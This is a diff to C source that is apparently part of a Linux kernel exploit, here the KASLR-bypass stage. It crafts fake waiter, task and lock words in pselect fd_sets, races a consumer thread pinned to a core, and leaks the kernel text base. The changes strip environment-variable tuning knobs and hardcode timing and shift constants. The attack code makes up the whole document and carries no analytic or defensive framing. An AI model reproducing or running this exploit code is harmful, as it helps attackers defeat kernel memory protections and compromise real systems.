@@ -2,9 +2,7 @@
 
 #define SLIDE_MAX_ATTEMPTS 20
 #define SLIDE_CONSUME_DELAY 2000
-#define SLIDE_CONSUME_USEC 0
 #define SLIDE_PSELECT_NFDS PSELECT_ROUTE_NFDS
-#define SLIDE_PSELECT_PAD_BYTES 0
 #define SLIDE_WAIT_SECONDS 30
 
 static uint32_t slide_f_wait;
@@ -24,69 +22,10 @@ static atomic_int slide_consume_stop;
 static atomic_int slide_consume_sched_ok;
 static atomic_int slide_consume_last_sched_ret;
 static atomic_int slide_consume_last_sched_errno;
-static int slide_runtime_shift = PSELECT_WAITER_WORD_SHIFT;
-
-static unsigned long slide_env_ulong(
-    const char *name, unsigned long def, unsigned long max) {
-  const char *arg = getenv(name);
-  char *end = NULL;
-  unsigned long value;
-
-  if (!arg || !*arg) {
-    return def;
-  }
-  errno = 0;
-  value = strtoul(arg, &end, 0);
-  if (errno || !end || *end || value > max) {
-    pr_warning("bad %s value=%s; using %lu\n", name, arg, def);
-    return def;
-  }
-  return value;
-}
-
-static unsigned long slide_enter_delay_usec(void) {
-  return slide_env_ulong("SLIDE_ENTER_DELAY_USEC",
-                         PSELECT_ENTER_DELAY_USEC, 1000000);
-}
-
-static unsigned long slide_consume_delay(void) {
-  return slide_env_ulong("SLIDE_CONSUME_DELAY", SLIDE_CONSUME_DELAY, 1000000);
-}
-
-static unsigned long slide_consume_usec(void) {
-  return slide_env_ulong("SLIDE_CONSUME_USEC", SLIDE_CONSUME_USEC, 1000000);
-}
-
-static unsigned long slide_consumer_core(void) {
-  return slide_env_ulong("SLIDE_CONSUMER_CORE", CONSUMER_CORE, 256);
-}
-
-static int slide_forced_shift(int *shift) {
-  const char *arg = getenv("SLIDE_SHIFT");
-
-  if (!arg || !*arg) {
-    return 0;
-  }
-  *shift = (int)slide_env_ulong("SLIDE_SHIFT", PSELECT_WAITER_WORD_SHIFT, 16);
-  return 1;
-}
-
-static int slide_group_shift(const char *name) {
-  const char *arg = getenv(name);
-
-  if (!arg || !*arg) {
-    return slide_runtime_shift;
-  }
-  return (int)slide_env_ulong(name, (unsigned long)slide_runtime_shift, 16);
-}
 
 int slide_pselect_words_per_set(void) {
   int bits_per_word = (int)(8 * sizeof(unsigned long));
   return (SLIDE_PSELECT_NFDS + bits_per_word - 1) / bits_per_word;
-}
-
-int slide_pselect_global_word(int waiter_word) {
-  return slide_runtime_shift + waiter_word;
 }
 
 int slide_pselect_put_global_word(
@@ -113,27 +52,6 @@ int slide_pselect_put_global_word(
   }
 }
 
-uint64_t slide_pselect_get_global_word(
-    const fd_set *in, const fd_set *out, const fd_set *ex,
-    int words_per_set, int global_word) {
-  if (global_word < 0) {
-    return 0;
-  }
-
-  int set_idx = global_word / words_per_set;
-  int word_idx = global_word % words_per_set;
-  switch (set_idx) {
-    case 0:
-      return fdset_get_word(in, word_idx);
-    case 1:
-      return fdset_get_word(out, word_idx);
-    case 2:
-      return fdset_get_word(ex, word_idx);
-    default:
-      return 0;
-  }
-}
-
 void slide_pselect_put_waiter_word(
     fd_set *in, fd_set *out, fd_set *ex, int words_per_set,
     int waiter_word, int shift, uint64_t value, const char *name) {
@@ -154,29 +72,26 @@ void prepare_slide_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
   FD_ZERO(ex);
 
   int words_per_set = slide_pselect_words_per_set();
-  int tree_shift = slide_group_shift("SLIDE_TREE_SHIFT");
-  int pi_shift = slide_group_shift("SLIDE_PI_SHIFT");
-  int tail_shift = slide_group_shift("SLIDE_TAIL_SHIFT");
+  int shift = PSELECT_WAITER_WORD_SHIFT;
   struct slide_waiter_word {
     int word;
     int shift;
     uint64_t value;
     const char *name;
   } words[] = {
-    {0, tree_shift, SLIDE_LOGGERS_0_1, "tree_pc"},
-    {1, tree_shift, 0, "tree_right"},
-    {2, tree_shift, SLIDE_RANDOM_BOOT_ID_DATA, "tree_left"},
-    {3, tree_shift, FAKE_WAITER_PRIO, "tree_prio"},
-    {4, tree_shift, 0, "tree_deadline"},
-    {5, pi_shift, SLIDE_LOGGERS_0_1, "pi_parent"},
-    {6, pi_shift, 0, "pi_right"},
-    {7, pi_shift, SLIDE_RANDOM_BOOT_ID_DATA, "pi_left"},
-    {8, pi_shift, FAKE_WAITER_PRIO, "pi_prio"},
-    {9, pi_shift, 0, "pi_deadline"},
-    {10, tail_shift,
-     env_flag("SLIDE_FAKE_TASK", 0) ? fake_task : SLIDE_INIT_TASK, "task"},
-    {11, tail_shift, fake_lock, "lock"},
-    {12, tail_shift, 3, "wake_state"},
+    {0, shift, SLIDE_LOGGERS_0_1, "tree_pc"},
+    {1, shift, 0, "tree_right"},
+    {2, shift, SLIDE_RANDOM_BOOT_ID_DATA, "tree_left"},
+    {3, shift, FAKE_WAITER_PRIO, "tree_prio"},
+    {4, shift, 0, "tree_deadline"},
+    {5, shift, SLIDE_LOGGERS_0_1, "pi_parent"},
+    {6, shift, 0, "pi_right"},
+    {7, shift, SLIDE_RANDOM_BOOT_ID_DATA, "pi_left"},
+    {8, shift, FAKE_WAITER_PRIO, "pi_prio"},
+    {9, shift, 0, "pi_deadline"},
+    {10, shift, SLIDE_INIT_TASK, "task"},
+    {11, shift, fake_lock, "lock"},
+    {12, shift, 3, "wake_state"},
   };
   for (size_t i = 0; i < sizeof(words) / sizeof(words[0]); i++) {
     struct slide_waiter_word *w = &words[i];
@@ -227,7 +142,7 @@ void slide_pselect_stack_copy(void) {
   prepare_slide_pselect_fdsets(&in, &out, &ex);
   pr_info("slide pselect setup shift=%d page=%016zx fake_lock=%016zx "
           "fake_w0=%016zx fake_task=%016zx\n",
-          slide_runtime_shift, page_base, fake_lock, fake_w0, fake_task);
+          PSELECT_WAITER_WORD_SHIFT, page_base, fake_lock, fake_w0, fake_task);
   pr_info("slide pselect before fd install nfds=%d\n", SLIDE_PSELECT_NFDS);
   open_slide_selected_fds(&in, &out, &ex, high_read);
   pr_info("slide pselect after fd install\n");
@@ -272,15 +187,7 @@ void slide_pselect_stack_copy(void) {
 
 void *slide_consumer_thread(void *arg __attribute__((unused))) {
   disable_rseq_for_thread();
-  unsigned long consumer_core = slide_consumer_core();
-  unsigned long consume_usec = slide_consume_usec();
-  unsigned long consume_delay = slide_consume_delay();
-  unsigned long enter_delay = slide_enter_delay_usec();
-
-  pin_to_core(consumer_core);
-  pr_info("slide consumer knobs core=%lu consume_usec=%lu "
-          "consume_delay=%lu enter_delay=%lu\n",
-          consumer_core, consume_usec, consume_delay, enter_delay);
+  pin_to_core(CONSUMER_CORE);
 
   int seen = 0;
   for (;;) {
@@ -295,12 +202,8 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
 
     seen = seq;
     atomic_store(&slide_consume_seen, seen);
-    if (consume_usec) {
-      usleep((useconds_t)consume_usec);
-    } else {
-      for (unsigned long spin = 0; spin < consume_delay; spin++) {
-        __asm__ volatile("yield" ::: "memory");
-      }
+    for (unsigned long spin = 0; spin < SLIDE_CONSUME_DELAY; spin++) {
+      __asm__ volatile("yield" ::: "memory");
     }
     if (atomic_load(&slide_consume_go) != seq) {
       int lost = atomic_load(&slide_consume_lost) + 1;
@@ -309,7 +212,7 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
     }
 
     if (seq == 1) {
-      usleep((useconds_t)enter_delay);
+      usleep(PSELECT_ENTER_DELAY_USEC);
     }
 
     int tid = atomic_load(&slide_waiter_tid);
@@ -486,26 +389,14 @@ uint64_t slide_child_leak_stext(void) {
 }
 
 int slide_leak_kernel_base(void) {
-  static const int shift_candidates[] = {PSELECT_WAITER_WORD_SHIFT};
-  int route_idx = 0;
-  int forced_shift = 0;
-  int use_forced_shift = slide_forced_shift(&forced_shift);
-
   for (int attempt = 1; attempt <= SLIDE_MAX_ATTEMPTS; attempt++) {
     page_base = prepare_good_kernel_page(PAGE_PAYLOAD_SLIDE);
     if (!page_base || !fake_lock) {
       continue;
     }
 
-    int shift_count =
-        (int)(sizeof(shift_candidates) / sizeof(shift_candidates[0]));
-    if (use_forced_shift) {
-      slide_runtime_shift = forced_shift;
-    } else {
-      slide_runtime_shift = shift_candidates[route_idx++ % shift_count];
-    }
     pr_info("slide attempt %d uses pselect shift=%d\n",
-            attempt, slide_runtime_shift);
+            attempt, PSELECT_WAITER_WORD_SHIFT);
 
     int raw_fds[2];
     SYSCHK(pipe(raw_fds));
@@ -543,7 +434,6 @@ int slide_leak_kernel_base(void) {
 
     kaslr_base = stext;
     kaslr_slide = kaslr_base - KIMAGE_TEXT_BASE;
-    kaslr_done = 1;
     pr_success("slide-kaslr-ok pid=%d base=%016llx slide=%016llx\n",
                getpid(), (unsigned long long)kaslr_base,
                (unsigned long long)kaslr_slide);
